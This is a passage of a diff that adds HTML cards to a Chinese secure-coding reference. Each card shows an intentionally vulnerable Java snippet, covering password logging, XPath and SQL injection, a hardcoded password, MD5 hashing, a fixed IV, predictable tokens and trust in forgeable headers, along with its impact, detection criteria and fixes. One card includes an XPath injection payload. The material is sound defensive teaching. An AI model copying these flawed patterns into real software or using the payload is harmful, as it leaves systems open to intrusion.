+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">10</span>
+    <span class="card-title-wrap">
+      <span class="card-title">信息通过服务器日志文件泄露</span>
+      <span class="card-meta">6.2.3.8 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void login(String username, String password) {
+    logger.info(&quot;login: user=&quot; + username + &quot;, password=&quot; + password); // 口令写日志
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">password(入参) → 字符串拼接 → logger.info → 服务端日志文件</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">日志文件被运维/第三方读取即泄露口令，且常在多个系统复用。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令、密钥、令牌、身份证等敏感信息写入服务端日志。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">记录的是脱敏值（如 \<em>\</em>\<em>\</em>1234）或非敏感业务数据，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">敏感字段禁止入日志；必须记录时脱敏；限制日志文件访问权限。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">11</span>
+    <span class="card-title-wrap">
+      <span class="card-title">信息通过调试日志文件泄露</span>
+      <span class="card-meta">6.2.3.9 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void pay(String cardNo) {
+    System.out.println(&quot;card=&quot; + cardNo);   // 调试输出包含敏感信息
+    e.printStackTrace();                     // 堆栈打到标准错误
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">cardNo(入参) → System.out.println → 控制台/调试日志文件</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">调试输出被采集到日志系统或暴露在控制台，泄露敏感数据。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">使用 System.out/err、printStackTrace 输出敏感数据或内部细节。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">输出内容为非敏感调试信息，且不落敏感数据，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">改用统一 logger 并关闭生产环境调试输出；删除 printStackTrace。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">12</span>
+    <span class="card-title-wrap">
+      <span class="card-title">信息通过持久Cookie泄露</span>
+      <span class="card-meta">6.2.3.10 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/login&quot;)
+public void login(HttpServletResponse resp, String token) {
+    Cookie c = new Cookie(&quot;authToken&quot;, token);  // 敏感令牌明文存入 Cookie
+    c.setMaxAge(60 * 60 * 24 * 30);              // 长期有效
+    resp.addCookie(c);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">token → Cookie.setValue → 客户端长期保存（无 HttpOnly/Secure）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">XSS 可窃取 Cookie；明文长期有效，令牌泄露后长期可用。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">敏感信息明文存入 Cookie，或 Cookie 缺 HttpOnly/Secure、有效期过长。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">Cookie 只存非敏感偏好设置，或已加密且设置 HttpOnly/Secure，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">敏感 Cookie 设 HttpOnly+Secure+合理有效期；令牌服务端可撤销。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">13</span>
+    <span class="card-title-wrap">
+      <span class="card-title">未检查的输入做为循环条件</span>
+      <span class="card-meta">6.2.3.11 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/loop&quot;)
+public void loop(@RequestParam String n) {
+    for (int i = 0; i &lt; Integer.parseInt(n); i++) {  // 循环次数来自外部
+        heavyOperation();
+    }
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">n(request) → parseInt → for 循环上界（无上界校验）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">n=2147483647 导致 CPU 长时间占满，形成拒绝服务。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">循环次数、递归深度、遍历范围等来自外部输入且无合理上限。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">输入有明确范围校验，或循环次数固定/由服务端决定，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">设置循环上限；对大批量任务改异步分页处理。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="数据处理">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">14</span>
+    <span class="card-title-wrap">
+      <span class="card-title">Xpath注入</span>
+      <span class="card-meta">6.2.3.12 · 数据处理</span>
+    </span>
+    <span class="card-cat">数据处理</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public Node find(String id) throws XPathExpressionException {
+    XPath xpath = XPathFactory.newInstance().newXPath();
+    String expr = &quot;//user[@id=&#x27;&quot; + id + &quot;&#x27;]&quot;;   // id 来自 request
+    return (Node) xpath.evaluate(expr, doc, XPathConstants.NODE);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">id(request) → XPath 表达式字符串拼接 → xpath.evaluate（sink）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">id=x&#x27; or &#x27;1&#x27;=&#x27;1 使条件恒真，绕过身份认证读取全部节点。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">外部输入拼进 XPath 表达式，改变查询语义。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">输入经参数化/严格白名单，或表达式不含用户可控数据，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">对 id 做白名单校验；改用变量绑定或 DOM 直接遍历。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">15</span>
+    <span class="card-title-wrap">
+      <span class="card-title">明文存储口令</span>
+      <span class="card-meta">6.2.6.1 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void register(String username, String password) {
+    String sql = &quot;INSERT INTO users(name, password) VALUES (&#x27;&quot;
+               + username + &quot;&#x27;,&#x27;&quot; + password + &quot;&#x27;)&quot;;  // 口令原文入库
+    jdbcTemplate.execute(sql);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">password(入参) → SQL INSERT → 数据库明文存储（sink）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">数据库一旦泄露，口令可直接登录；用户常多站复用，扩大危害。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令未经散列/加密直接持久化。注意此例同时命中 SQL 注入（6.2.3.4），一段代码可命中多类。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">入库前已用 bcrypt/Argon2/PBKDF2 加盐单向散列，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">BCrypt.hashpw(password, BCrypt.gensalt()) 后入库，并用参数化 SQL。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">16</span>
+    <span class="card-title-wrap">
+      <span class="card-title">存储可恢复的口令</span>
+      <span class="card-meta">6.2.6.2 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public String store(String password) {
+    return Base64.getEncoder()
+                 .encodeToString(password.getBytes(StandardCharsets.UTF_8));
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">password → Base64 编码（可逆）→ 存储（可解码还原原文）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">编码不是加密，任何人 Base64.decode 即得原文口令。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令用可逆方式（ Base64、加密、异或变换）存储，可被还原。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用单向加盐散列，无法反推原文，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">改为 bcrypt/Argon2 等单向加盐散列。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">17</span>
+    <span class="card-title-wrap">
+      <span class="card-title">口令硬编码</span>
+      <span class="card-meta">6.2.6.3 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public class DbConfig {
+    private static final String DB_PASSWORD = &quot;Root@2024&quot;;  // 写死口令
+    public Connection connect() throws SQLException {
+        return DriverManager.getConnection(URL, &quot;admin&quot;, DB_PASSWORD);
+    }
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">源码常量 DB\_PASSWORD → getConnection（凭证写死在代码中）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">二进制/源码泄露即暴露生产口令；口令轮换需重新发版。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">源代码中写死口令、密钥、令牌、证书私钥等凭证。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">从配置文件、环境变量或密钥管理服务读取，且不入代码库，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">密钥托管（KMS/Vault）；代码只引用密钥标识；定期轮换。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">18</span>
+    <span class="card-title-wrap">
+      <span class="card-title">依赖referer字段进行身份鉴别</span>
+      <span class="card-meta">6.2.6.4 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/admin&quot;)
+public String admin(HttpServletRequest req) {
+    String ref = req.getHeader(&quot;Referer&quot;);
+    if (ref != null &amp;&amp; ref.startsWith(&quot;https://admin.example.com/&quot;)) {
+        return adminPage();      // 仅凭 Referer 放行管理功能
+    }
+    return &quot;forbidden&quot;;
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">Referer 请求头（客户端完全可控）→ startsWith 判断 → 授权放行</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者伪造 Referer 头即可绕过鉴权访问管理功能。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用 Referer、User-Agent 等客户端可伪造字段做身份鉴别。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">Referer 仅用于统计/溯源，不参与鉴权决策，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">使用服务端会话 + 角色权限校验（Spring Security 等）。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">19</span>
+    <span class="card-title-wrap">
+      <span class="card-title">Cookie中的敏感信息明文存储</span>
+      <span class="card-meta">6.2.6.5 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/profile&quot;)
+public void profile(HttpServletResponse resp, User user) {
+    resp.addCookie(new Cookie(&quot;idCard&quot;, user.getIdCard()));   // 身份证号明文
+    resp.addCookie(new Cookie(&quot;balance&quot;, String.valueOf(user.getBalance())));
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">身份证号/余额 → Cookie 明文写回客户端浏览器</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">敏感个人信息暴露在客户端，易被窃取或篡改。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">敏感个人信息（身份证、账号、余额等）明文放入 Cookie。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">Cookie 中只含无敏感性的会话标识且加密，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">不在 Cookie 存敏感数据；改存服务端会话 ID，敏感数据留服务端。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">20</span>
+    <span class="card-title-wrap">
+      <span class="card-title">敏感信息明文传输</span>
+      <span class="card-meta">6.2.6.6 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void pay(String cardNo) throws IOException {
+    new URL(&quot;http://pay.example.com/api?cardNo=&quot; + cardNo).openStream();
+    // http 明文传输银行卡号
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">cardNo → URL 参数 → http 明文链路传输（sink）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">中间人抓包即可获得银行卡号、口令等敏感信息。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令、卡号、令牌等敏感信息通过 http 明文通道传输。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">全程 HTTPS/TLS 加密传输（含内部服务间调用），则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">强制 HTTPS；HSTS；敏感参数放 POST body 而非 URL。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">21</span>
+    <span class="card-title-wrap">
+      <span class="card-title">使用已破解或危险的加密算法</span>
+      <span class="card-meta">6.2.6.7 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public String hash(String password) {
+    MessageDigest md = MessageDigest.getInstance(&quot;MD5&quot;);   // MD5 已破解
+    return new String(md.digest(password.getBytes()));
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">password → MessageDigest(MD5) → 散列值（弱算法）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">MD5/SHA-1 可被碰撞或暴力破解；DES 可被穷举。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">使用 MD5、SHA-1、DES、RC4、ECB 模式等已被破解或不安全的算法。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">MD5 仅用于非安全用途（文件校验和），不用于口令/签名，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">口令用 bcrypt/Argon2；加密用 AES-256-GCM 或 RSA-OAEP。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">22</span>
+    <span class="card-title-wrap">
+      <span class="card-title">可逆的散列算法</span>
+      <span class="card-meta">6.2.6.8 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public String myHash(String s) {          // 声称&quot;散列&quot;，实为可逆变换
+    StringBuilder sb = new StringBuilder();
+    for (char c : s.toCharArray()) sb.append((char) (c + 1));
+    return sb.toString();                   // 每个字符减 1 即可还原
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">明文 → 字符位移变换 → 伪散列（可逆）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者拿到“散列值”可直接逆推出原始口令。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">使用可逆算法充当散列，或自研“散列”能被还原。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用不可逆的标准散列算法（配合盐），则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">改用标准单向散列（SHA-256/bcrypt/Argon2），不自研密码算法。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">23</span>
+    <span class="card-title-wrap">
+      <span class="card-title">密码分组链接模式未使用随机初始化矢量</span>
+      <span class="card-meta">6.2.6.9 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public byte[] encrypt(byte[] data, Key key) throws Exception {
+    Cipher cipher = Cipher.getInstance(&quot;AES/CBC/PKCS5Padding&quot;);
+    IvParameterSpec iv = new IvParameterSpec(new byte[16]); // 固定全零 IV
+    cipher.init(Cipher.ENCRYPT_MODE, key, iv);
+    return cipher.doFinal(data);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">固定 IV → Cipher.init → CBC 加密（相同明文产生相同密文）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">固定 IV 会泄露明文模式，可实施重放、篡改等攻击。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">CBC 等模式使用固定、全零或可预测的初始化向量。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">每次加密使用 SecureRandom 生成随机 IV，且不重复，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">每次生成随机 IV，随密文一起存储；改用 AES-GCM 更佳。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">24</span>
+    <span class="card-title-wrap">
+      <span class="card-title">不充分的随机数</span>
+      <span class="card-meta">6.2.6.10 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public String newToken() {
+    return String.valueOf(new Random().nextInt(1000000));  // 可预测随机源
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">java.util.Random 线性同余 → token（可由少量样本推算种子）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者观测几个 token 即可预测后续令牌，冒充他人会话。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">令牌、会话 ID、密钥、验证码使用 Random 等可预测随机源。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用 SecureRandom（CSPRNG），且不用于非安全场景之外，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">改用 SecureRandom；令牌长度足够（≥128 bit）。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">25</span>
+    <span class="card-title-wrap">
+      <span class="card-title">安全关键的行为依赖反向域名解析</span>
+      <span class="card-meta">6.2.6.11 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public boolean trusted(String clientIp) throws UnknownHostException {
+    String host = InetAddress.getByName(clientIp).getHostName();  // 反向 DNS
+    return host.endsWith(&quot;.corp&quot;);   // 用反查结果做授权
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">clientIp → 反向 DNS 解析 → 主机名 endsWith → 授权决策</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者控制 PTR 记录即可伪造可信域名，绕过访问控制。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用反向域名解析结果做鉴权/授权等安全决策。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">反查仅用于日志展示、审计辅助，不参与安全判断，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">授权基于已认证的账号身份和角色，不依赖 DNS 反查。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">26</span>
+    <span class="card-title-wrap">
+      <span class="card-title">关键参数篡改</span>
+      <span class="card-meta">6.2.6.12 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/order&quot;)
+public Order create(@RequestParam double price, @RequestParam int userId) {
+    return orderService.create(userId, price);   // 价格由客户端传，服务端直接采信
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">price/userId(request) → 直接写入订单（服务端未二次核定）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者改 price=0.01 下单，或改 userId 操作他人数据。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">价格、折扣、用户 ID、审批状态等关键业务参数取自客户端且服务端不校验。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">参数由服务端计算得出，或带签名/服务端会话校验，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">价格服务端查库计算；用户身份取会话，不信任入参。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">27</span>
+    <span class="card-title-wrap">
+      <span class="card-title">没有要求使用强口令</span>
+      <span class="card-meta">6.2.6.13 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public boolean checkPassword(String pwd) {
+    return pwd != null &amp;&amp; !pwd.isEmpty();    // 只校验非空
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">pwd → 仅非空判断 → 注册/登录通过</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">用户可设 123456 等弱口令，易被暴力破解或撞库。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令策略过松，不校验长度、复杂度、常见弱口令。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">存在明确的强度策略（长度+字符种类+黑名单）校验，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">强制最小长度与复杂度；校验弱口令字典；支持 MFA。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">28</span>
+    <span class="card-title-wrap">
+      <span class="card-title">没有对口令域进行掩饰</span>
+      <span class="card-meta">6.2.6.14 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>&lt;input type=&quot;text&quot; name=&quot;password&quot; value=&quot;123456&quot;&gt;
+&lt;!-- 口令框未掩码；或日志/回显打印明文口令 --&gt;</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">password 值 → 明文文本框回显 / 明文输出</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">肩窥可见口令；浏览器缓存或截图泄露。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令输入框未掩码，或界面/日志/回显中明文显示口令。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">输入框 type=password，且任何响应/日志不明文回显口令，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">使用 type=password；禁止回填口令明文；输出一律脱敏。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">29</span>
+    <span class="card-title-wrap">
+      <span class="card-title">依赖未经验证和完整性检查的cookie</span>
+      <span class="card-meta">6.2.6.15 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/admin&quot;)
+public String admin(HttpServletRequest req) {
+    Cookie[] cookies = req.getCookies();
+    String role = cookies[0].getValue();         // 直接信任 Cookie 中的角色
+    if (&quot;admin&quot;.equals(role)) return adminPage();
+    return &quot;forbidden&quot;;
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">Cookie.role(客户端可控) → equals 判断 → 授权放行</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者修改 Cookie 中 role=admin 即获得管理员权限。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">直接信任 Cookie 内容（角色、身份、权限），未做签名或完整性校验。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">Cookie 带服务端签名/MAC，且校验通过后才使用，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">身份与角色放服务端会话；敏感 Cookie 签名防篡改。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">30</span>
+    <span class="card-title-wrap">
+      <span class="card-title">通过用户控制的SQL关键字绕过授权</span>
+      <span class="card-meta">6.2.6.16 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/orders&quot;)
+public List&lt;Order&gt; list(@RequestParam String sort) {
+    String sql = &quot;SELECT * FROM orders WHERE owner=&quot; + currentUser()
+               + &quot; ORDER BY &quot; + sort;      // sort 来自 request
+    return jdbcTemplate.query(sql, ORDER_MAPPER);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">sort(request) → 拼进 SQL 关键字 ORDER BY → 执行（绕过授权/注入）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">sort 传入子查询或 UNION 构造，读取他人数据或绕过 WHERE 条件。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用户输入控制 SQL 关键字或子句（ORDER BY、GROUP BY、WHERE 片段）。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">关键字来自服务端枚举白名单，输入只作绑定参数，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">sort 用白名单映射到固定列名；用户输入只通过 ? 绑定。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">31</span>
+    <span class="card-title-wrap">
+      <span class="card-title">HTTPS会话中的敏感cookie没有设置安全属性</span>
+      <span class="card-meta">6.2.6.17 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
